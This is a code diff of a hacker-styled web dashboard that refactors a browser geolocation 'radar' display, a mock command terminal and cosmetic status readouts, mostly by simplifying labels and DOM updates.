             const status = document.getElementById('radarStatus');
-            const tag = document.getElementById('radarSignalTag');
             const place = document.getElementById('radarPlace');
             const coords = document.getElementById('radarCoords');
             const acc = document.getElementById('radarAcc');
             const kin = document.getElementById('radarKin');
             const mapLink = document.getElementById('radarMapLink');
             const sweep = document.getElementById('radarSweepGroup');
-            const ping = document.getElementById('radarPing');
 
             if (!navigator.geolocation) {
                 status.textContent = 'UNSUPPORTED';
-                tag.textContent = 'ERR';
                 setRadarControlsState('idle');
                 return;
             }
@@ -997,21 +839,15 @@
             bestFix = null;
             playExec();
             status.textContent = 'SCANNING...';
-            tag.textContent = 'LIVE';
-            tag.style.color = 'var(--green)';
             sweep.classList.remove('paused');
-            ping.classList.add('active');
             setRadarControlsState('scanning');
 
             radarWatchId = navigator.geolocation.watchPosition(
                 async pos => {
                     const { latitude, longitude, accuracy, speed, altitude } = pos.coords;
-
                     if (bestFix) {
                         const dist = haversineMeters(bestFix.latitude, bestFix.longitude, latitude, longitude);
-                        const worseAccuracy = accuracy > bestFix.accuracy * 2.5 && accuracy > 150;
-                        const impossibleJump = dist > 2000 && accuracy >= bestFix.accuracy;
-                        if (worseAccuracy || impossibleJump) {
+                        if ((accuracy > bestFix.accuracy * 2.5 && accuracy > 150) || (dist > 2000 && accuracy >= bestFix.accuracy)) {
                             status.textContent = 'GLITCH FILTERED';
                             return;
                         }
@@ -1021,7 +857,7 @@
                     lastFixAt = Date.now();
                     playBlip();
 
-                    status.textContent = accuracy <= 35 ? 'PINPOINT LOCK' : 'LOCKED (TRACKING)';
+                    status.textContent = accuracy <= 35 ? 'PINPOINT LOCK' : 'LOCKED';
                     setRadarControlsState('locked');
                     coords.textContent = `${latitude.toFixed(5)}, ${longitude.toFixed(5)}`;
                     acc.textContent = `±${Math.round(accuracy)}m`;
@@ -1036,18 +872,12 @@
 
                     const resolved = await resolvePlaceName(latitude, longitude);
                     place.textContent = resolved;
-                    lastRadarText = `RADAR LOCK | ${resolved} | ${latitude.toFixed(5)}, ${longitude.toFixed(5)} | ±${Math.round(accuracy)}m`;
+                    lastRadarText = `${resolved} | ${latitude.toFixed(5)}, ${longitude.toFixed(5)} | ±${Math.round(accuracy)}m`;
                 },
                 err => {
-                    status.textContent = err.code === 1 ? 'PERMISSION DENIED' : `ERROR (${err.code})`;
-                    tag.textContent = 'BLOCKED';
-                    tag.style.color = 'var(--accent)';
+                    status.textContent = err.code === 1 ? 'DENIED' : `ERR ${err.code}`;
                     place.textContent = 'BLOCKED';
-                    coords.textContent = '-- , --';
-                    acc.textContent = '--';
-                    kin.textContent = '--';
                     sweep.classList.add('paused');
-                    ping.classList.remove('active');
                     mapLink.style.display = 'none';
                     setRadarControlsState('idle');
                 },
@@ -1061,11 +891,8 @@
                 radarWatchId = null;
             }
             document.getElementById('radarSweepGroup').classList.add('paused');
-            document.getElementById('radarPing').classList.remove('active');
             if (resetStatus) {
                 document.getElementById('radarStatus').textContent = 'STOPPED';
-                document.getElementById('radarSignalTag').textContent = 'IDLE';
-                document.getElementById('radarSignalTag').style.color = 'var(--text-muted)';
                 setRadarControlsState('idle');
             }
         }
@@ -1074,8 +901,8 @@
             const payload = lastRadarText || document.getElementById('radarCoords').textContent;
             navigator.clipboard?.writeText(payload);
             const btn = document.getElementById('copyRadarBtn');
-            btn.innerText = 'COPIED';
-            setTimeout(() => (btn.innerText = 'COPY INTEL'), 1200);
+            btn.textContent = 'Copied';
+            setTimeout(() => (btn.textContent = 'Copy Intel'), 1200);
         }
 
         function executeManualCommand() {
@@ -1084,16 +911,16 @@
             const val = input.value.trim().toLowerCase();
             if (!val) return;
             const screen = document.getElementById('terminalScreen');
-            screen.innerHTML += `\n\n<span class="cmd-green">kali@darkxcyberxz:~$</span> ${val}\n`;
+            screen.innerHTML += `\n\n<span class="tok-ok">$ ${val}</span>\n`;
             if (val === 'clear') displayTerminalContent();
             else if (val === 'simulate') runSimulation();
             else if (val === 'radar') requestLocationRadar();
             else if (val === 'radar stop') stopLocationRadar();
-            else if (val === 'help') screen.innerHTML += "[HELP] Commands: simulate, radar, radar stop, clear, help or tool code.\n";
+            else if (val === 'help') screen.innerHTML += 'Commands: simulate, radar, radar stop, clear, help or module code.\n';
             else {
                 const found = arsenal.find(t => t.name.toLowerCase().includes(val) || t.code.toLowerCase() === val);
                 if (found) selectTool(found.id);
-                else screen.innerHTML += "[!] Unknown command.\n";
+                else screen.innerHTML += 'Unknown command.\n';
             }
             input.value = '';
             screen.scrollTop = screen.scrollHeight;
@@ -1105,14 +932,14 @@
 
         setInterval(() => {
             const now = new Date();
-            document.getElementById('utcClock').innerText = now.toUTCString().split(' ')[4] + " UTC";
+            document.getElementById('utcClock').textContent = now.toUTCString().split(' ')[4] + ' UTC';
             if (lastFixAt) {
                 const sec = Math.max(0, Math.floor((Date.now() - lastFixAt) / 1000));
                 document.getElementById('radarAge').textContent = `${sec}s ago`;
             }
-            if (Math.random() > 0.6) {
-                document.getElementById('cpuUsage').innerText = Math.floor(14 + Math.random() * 15) + "%";
-                document.getElementById('pingVal').innerText = Math.floor(11 + Math.random() * 8) + "ms";
+            if (Math.random() > 0.65) {
+                document.getElementById('cpuUsage').textContent = Math.floor(14 + Math.random() * 14) + '%';
+                document.getElementById('pingVal').textContent = Math.floor(11 + Math.random() * 7) + 'ms';
             }
         }, 1000);
 
